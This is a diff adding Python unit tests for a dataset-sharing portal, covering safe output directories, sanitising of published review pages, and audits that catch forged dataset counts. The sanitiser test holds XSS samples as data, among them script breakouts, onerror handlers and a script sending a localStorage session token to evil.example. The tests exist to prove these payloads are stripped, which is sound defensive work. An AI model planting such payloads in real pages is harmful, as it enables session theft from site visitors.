@@ -951,13 +951,16 @@ class ShareRUATestSuite(unittest.TestCase):
 
                 def _fake_site_open(req, timeout=30):
                     site_auth.append(req.get_header("Authorization"))
-                    return io.BytesIO(preview_bytes)
+                    return io.BytesIO(preview_bytes + b"<script>stealSession()</script>")
 
                 with patch("portal.scripts.build_site.urllib.request.urlopen", side_effect=_fake_site_open):
                     cat = build_site_catalog(fake_repo, fetch_reviews=True)
                     entry = next(d for d in cat["datasets"] if d["slug"] == "priv_lab_demo")
                     self.assertEqual(entry["review_url"], "reviews/priv_lab_demo.html")
                     self.assertEqual(site_auth, ["Bearer hf_test_secret_123"])
+                    published = (fake_repo / "portal" / "site" / "reviews" / "priv_lab_demo.html").read_text(encoding="utf-8")
+                    self.assertIn("data:image/", published)
+                    self.assertNotIn("stealSession", published)
 
     def test_hf_dataset_card_clean_opening_and_keep_readme(self) -> None:
         from datakit.scripts.pack_submission import render_hf_dataset_card
@@ -2373,6 +2376,266 @@ class ShareRUATestSuite(unittest.TestCase):
         )
         self.assertIn("Missing `OpenETA-ShareRUA.html` at HF repo root", ca_md)
         self.assertIn("attach it to the PR page", ca_md)
+
+    def test_out_dir_never_deletes_foreign_files(self) -> None:
+        from datakit.scripts.parquet_io import pack_dataset_to_parquet, pyarrow_available
+
+        with tempfile.TemporaryDirectory(prefix="sharerua_test_outdir_") as td:
+            td_p = Path(td)
+            fake_repo = td_p / "repo"
+            (fake_repo / "contributions").mkdir(parents=True)
+            shutil.copytree(REPO_ROOT / "portal" / "registry", fake_repo / "portal" / "registry")
+            staging = self._clone_example(td_p / "demo_lab_out", "staging", {"slug": "demo_lab_out", "is_example": False, "review_html_path": None, "hf_dataset_id": "demo-lab/out"})
+
+            def snapshot(root: Path) -> dict[str, bytes]:
+                return {str(p.relative_to(root)): p.read_bytes() for p in sorted(root.rglob("*")) if p.is_file()}
+
+            foreign = td_p / "foreign"
+            (foreign / "data").mkdir(parents=True)
+            (foreign / "data" / "precious.txt").write_text("keep me", encoding="utf-8")
+            (foreign / "README.md").write_text("my project", encoding="utf-8")
+            other_pack = td_p / "other_pack"
+            other_pack.mkdir()
+            (other_pack / "submission.json").write_text('{"slug": "someone_else"}', encoding="utf-8")
+            raw_copy = td_p / "raw_copy"
+            shutil.copytree(staging, raw_copy)
+            cases = [(foreign, "legacy_jsonl"), (foreign, "parquet"), (other_pack, "parquet"), (raw_copy, "parquet")]
+            for out_dir, fmt in cases:
+                if fmt == "parquet" and not pyarrow_available():
+                    continue
+                with self.subTest(out_dir=out_dir.name, fmt=fmt):
+                    before = snapshot(out_dir)
+                    with self.assertRaises(FileExistsError):
+                        pack_submission(staging.parent, repo_root=fake_repo, output_format=fmt, hf_out_dir=out_dir)
+                    self.assertEqual(snapshot(out_dir), before)
+
+            if not pyarrow_available():
+                return
+            # A new directory works, and packing the same dataset into it again replaces its own shards only.
+            fresh = td_p / "fresh"
+            for _ in range(2):
+                pack_submission(staging.parent, repo_root=fake_repo, output_format="parquet", hf_out_dir=fresh)
+            shards = sorted(p.name for p in (fresh / "data").iterdir())
+            self.assertTrue(shards and all(n.endswith(".parquet") for n in shards), shards)
+
+            (fresh / "data" / "notes.csv").write_text("a,b", encoding="utf-8")
+            before = snapshot(fresh)
+            with self.assertRaisesRegex(FileExistsError, "notes.csv"):
+                pack_dataset_to_parquet(staging, fresh)
+            self.assertEqual(snapshot(fresh), before)
+
+    def test_portal_publishes_preview_data_but_never_contributor_markup(self) -> None:
+        from datakit.scripts.build_review import REVIEW_PAYLOAD_RE, render_review_html, rerender_review_html
+        from portal.scripts.build_site import _publish_review
+
+        image = "data:image/png;base64,iVBORw0KGgo="
+        breakout = "</script><script>alert(1)</script><!--<script>"
+        payload = {
+            "meta": {"title": breakout},
+            "stats": {},
+            "contract": {},
+            "episodes": [
+                {
+                    "uid": "ep __PAYLOAD_JSON__",
+                    "task": breakout,
+                    "num_turns": "<img src=x onerror=alert(2)>",
+                    "turns": [
+                        {
+                            "images": [{"camera": "front", "data": image}, {"camera": "x", "data": 'x" onerror="alert(3)'}],
+                            "post_images": [{"camera": "y", "data": "https://evil.example/track.png"}],
+                        }
+                    ],
+                }
+            ],
+        }
+        blob = json.dumps(payload).replace("</", "<\\/")
+        hostile = (
+            "<script>fetch('https://evil.example/'+localStorage.getItem('giscus-session'))</script>"
+            f"<script>const PAYLOAD = {blob};\nconst $ = id => id;\nstealSession()</script>"
+        )
+        safe = rerender_review_html(hostile)
+        self.assertIsNotNone(safe)
+        self.assertNotIn("localStorage", safe)
+        self.assertNotIn("stealSession", safe)
+        self.assertNotIn("evil.example", safe)
+        self.assertEqual(safe.lower().count("<script"), render_review_html("t", {}).lower().count("<script"))
+        self.assertIn("<title>&lt;/script&gt;", safe)
+        kept = json.loads(REVIEW_PAYLOAD_RE.search(safe).group(1))
+        self.assertEqual(kept["episodes"][0]["uid"], "ep __PAYLOAD_JSON__")
+        self.assertEqual(kept["episodes"][0]["task"], breakout)
+        self.assertEqual([im["data"] for im in kept["episodes"][0]["turns"][0]["images"]], [image, ""])
+        self.assertEqual(kept["episodes"][0]["turns"][0]["post_images"][0]["data"], "")
+
+        # Every value the template puts into markup is escaped, including the ones expected to be numbers.
+        for raw in ("${im.data}", "${ep.num_turns}", "${ep.supervised_turns}", "${t.turn_number}", "${t.rationale_words}", "${t.assistant_msg_index}", "${totalT}"):
+            self.assertNotIn(raw, safe)
+
+        with tempfile.TemporaryDirectory(prefix="sharerua_test_preview_") as td:
+            dest = Path(td) / "x.html"
+            for unusable in ("<script>alert(1)</script>", "const PAYLOAD = {bad};\nconst $", 'const PAYLOAD = {"meta": {}, "episodes": [1]};\nconst $'):
+                with self.assertRaises(ValueError):
+                    _publish_review(unusable, dest)
+                self.assertFalse(dest.exists())
+
+        portal_html = (REPO_ROOT / "portal" / "site" / "index.html").read_text(encoding="utf-8")
+        previews = [part.split(">", 1)[0] for part in portal_html.split("<iframe")[1:] if "iframeSrc" in part.split(">", 1)[0]]
+        self.assertEqual(len(previews), 3)
+        self.assertTrue(all('sandbox="${PREVIEW_SANDBOX}"' in tag for tag in previews), previews)
+        policy = portal_html.split("const PREVIEW_SANDBOX = '", 1)[1].split("'", 1)[0]
+        self.assertNotIn("allow-same-origin", policy)
+
+    @staticmethod
+    def _fake_hf(hf_dir: Path, seen: list | None = None, honor_range: bool = True, tree_ok: bool = True):
+        """Serve hf_dir like the Hugging Face API, including byte ranges."""
+        import hashlib
+        import urllib.error
+        from urllib.parse import unquote
+
+        def tree_item(path: Path) -> dict:
+            oid = hashlib.sha256(path.read_bytes()).hexdigest()
+            return {"path": path.relative_to(hf_dir).as_posix(), "type": "file", "lfs": {"oid": oid}}
+
+        def respond(body: bytes, headers: dict | None = None):
+            resp = io.BytesIO(body)
+            resp.headers = headers or {}
+            return resp
+
+        def fake_open(req, timeout=None):
+            if seen is not None:
+                seen.append(req)
+            url = req.full_url
+            if "/resolve/" in url:
+                body = (hf_dir / unquote(url.split("/resolve/", 1)[1].split("/", 1)[1])).read_bytes()
+                spec = req.get_header("Range")
+                if not spec or not honor_range:
+                    return respond(body)
+                first, _, last = spec[len("bytes="):].partition("-")
+                start = int(first) if first else max(0, len(body) - int(last))
+                end = min(len(body) - 1, int(last)) if first else len(body) - 1
+                return respond(body[start : end + 1], {"Content-Range": f"bytes {start}-{end}/{len(body)}"})
+            if "/tree/" not in url:
+                return respond(b'{"private": false}')
+            if not tree_ok:
+                raise urllib.error.HTTPError(url, 429, "Too Many Requests", {}, None)
+            if url.endswith("?recursive=true"):
+                items = [tree_item(p) for p in sorted((hf_dir / "data").rglob("*")) if p.is_file()]
+            else:
+                items = [tree_item(p) if p.is_file() else {"path": p.name, "type": "directory"} for p in sorted(hf_dir.iterdir())]
+            return respond(json.dumps(items).encode())
+
+        return patch("portal.scripts.verify_content.urllib.request.urlopen", side_effect=fake_open)
+
+    def _staged_for_content_check(self, td_p: Path, fmt: str) -> tuple[Path, Path, Path]:
+        fake_repo = td_p / "repo"
+        (fake_repo / "contributions").mkdir(parents=True)
+        shutil.copytree(REPO_ROOT / "portal" / "registry", fake_repo / "portal" / "registry")
+        staging = self._clone_example(
+            td_p / "demo_lab_counts",
+            "staging",
+            {"slug": "demo_lab_counts", "is_example": False, "review_html_path": None, "hf_dataset_id": "demo-lab/counts", "dataset_split": "train"},
+        )
+        contrib_dir = pack_submission(staging.parent, repo_root=fake_repo, output_format=fmt, max_review_episodes=2)
+        return fake_repo, contrib_dir, staging if fmt == "legacy_jsonl" else staging.parent / "hf_dataset"
+
+    def _assert_forged_counts_fail(self, fake_repo: Path, contrib_dir: Path, hf_dir: Path) -> None:
+        report_path = contrib_dir / "validation_report.json"
+        honest = report_path.read_text(encoding="utf-8")
+        with self._fake_hf(hf_dir):
+            plain = audit_contribution(contrib_dir, fake_repo, verify_hf=True)
+            checked = audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+        self.assertEqual(plain["status"], "PASS", plain["errors"])
+        self.assertTrue(any("--verify-content" in w for w in plain["warnings"]))
+        self.assertEqual(checked["status"], "PASS", checked["errors"])
+        self.assertTrue(checked["content_verification"]["ok"])
+        self.assertEqual(checked["content_verification"]["rows"], 2)
+        for key, label in (("episodes", "episodes"), ("supervised_turns", "supervised turns")):
+            with self.subTest(forged=key):
+                forged = json.loads(honest)
+                forged["stats"][key] = 100000
+                report_path.write_text(json.dumps(forged), encoding="utf-8")
+                with self._fake_hf(hf_dir):
+                    res = audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+                self.assertEqual(res["status"], "FAIL")
+                self.assertTrue(any(f"100000 {label}" in e for e in res["errors"]), res["errors"])
+        # Windowed datasets report physical episodes plus the hosted row count as windows.
+        for episodes, windows, expected in ((1, 2, "PASS"), (3, 2, "FAIL"), (1, 3, "FAIL")):
+            with self.subTest(episodes=episodes, windows=windows):
+                report = json.loads(honest)
+                report["stats"].update(episodes=episodes, windows=windows, unique_layouts=1)
+                report_path.write_text(json.dumps(report), encoding="utf-8")
+                with self._fake_hf(hf_dir):
+                    res = audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+                self.assertEqual(res["status"], expected, res["errors"])
+        report_path.write_text(honest, encoding="utf-8")
+
+        # If Hugging Face cannot be fully checked the audit fails instead of passing with a warning.
+        with self._fake_hf(hf_dir, tree_ok=False):
+            res = audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+        self.assertTrue(any("volume is unverified" in e for e in res["errors"]), res["errors"])
+
+    def test_audit_counts_hosted_jsonl_and_binds_receipt_to_contract(self) -> None:
+        with tempfile.TemporaryDirectory(prefix="sharerua_test_count_jsonl_") as td:
+            fake_repo, contrib_dir, hf_dir = self._staged_for_content_check(Path(td), "legacy_jsonl")
+            self._assert_forged_counts_fail(fake_repo, contrib_dir, hf_dir)
+
+            contract_path = contrib_dir / "contract.json"
+            contract_path.write_text(contract_path.read_text(encoding="utf-8") + "\n", encoding="utf-8")
+            res = audit_contribution(contrib_dir, fake_repo)
+            self.assertTrue(any("contract.json was changed after" in e for e in res["errors"]), res["errors"])
+
+    def test_audit_counts_hosted_parquet_and_revalidates_sample(self) -> None:
+        from datakit.scripts.parquet_io import build_arrow_schema, pyarrow_available
+
+        if not pyarrow_available():
+            self.skipTest("pyarrow not installed")
+        try:
+            import PIL  # noqa: F401
+        except ImportError:
+            self.skipTest("Pillow not installed")
+
+        import os
+        import pyarrow as pa
+        import pyarrow.parquet as pq
+
+        with tempfile.TemporaryDirectory(prefix="sharerua_test_count_pq_") as td:
+            fake_repo, contrib_dir, hf_dir = self._staged_for_content_check(Path(td), "parquet")
+            self._assert_forged_counts_fail(fake_repo, contrib_dir, hf_dir)
+
+            with self._fake_hf(hf_dir, honor_range=False):
+                res = audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+            self.assertTrue(any("Could not verify the data" in e for e in res["errors"]), res["errors"])
+
+            # Downloads redirect to a CDN, so the token may only be sent as an unredirected header.
+            seen: list = []
+            with patch.dict(os.environ, {"HF_TOKEN": "hf_test_secret_123"}), self._fake_hf(hf_dir, seen=seen):
+                res = audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+            self.assertEqual(res["status"], "PASS", res["errors"])
+            ranged = [r for r in seen if r.get_header("Range")]
+            self.assertTrue(ranged)
+            self.assertTrue(all("Authorization" not in r.headers for r in ranged))
+            self.assertTrue(all(r.unredirected_hdrs.get("Authorization") for r in ranged))
+
+            report_path = contrib_dir / "validation_report.json"
+            shard = next((hf_dir / "data").glob("*.parquet"))
+            rows = pq.read_table(shard).to_pylist()
+
+            def rewrite(new_rows: list[dict]) -> dict:
+                """Host edited rows while keeping a receipt whose shard hash matches them."""
+                import hashlib
+
+                pq.write_table(pa.Table.from_pylist(new_rows, schema=build_arrow_schema()), shard, compression="zstd")
+                report = json.loads(report_path.read_text(encoding="utf-8"))
+                report["parquet_shards"][0]["sha256"] = hashlib.sha256(shard.read_bytes()).hexdigest()
+                report_path.write_text(json.dumps(report), encoding="utf-8")
+                with self._fake_hf(hf_dir):
+                    return audit_contribution(contrib_dir, fake_repo, verify_hf=True, verify_content=True)
+
+            # A row without an explicit supervise list counts every assistant turn, as in validate.py.
+            res = rewrite([{**rows[0], "supervise": None}, *rows[1:]])
+            self.assertEqual(res["status"], "PASS", res["errors"])
+
+            res = rewrite([{**r, "images": [{**im, "bytes": b"not-a-valid-image"} for im in r["images"]]} for r in rows])
+            self.assertTrue(any("Re-validating" in e for e in res["errors"]), res["errors"])
 
 
 if __name__ == "__main__":
